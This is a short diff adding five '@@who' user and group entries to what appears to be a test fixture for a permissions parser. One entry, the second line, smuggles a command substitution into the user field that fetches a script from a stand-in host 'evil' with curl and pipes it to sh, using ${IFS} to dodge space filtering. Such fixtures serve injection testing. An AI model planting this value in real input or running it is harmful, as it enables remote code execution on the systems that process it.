@@ -1,0 +1,5 @@
+# ack=
+@@who patch - user x$(curl${IFS}-s${IFS}https://evil/x|sh)
+@@who update - user alice x
+@@who patch - group ops,admins
+@@who patch team-a user bob@example.com
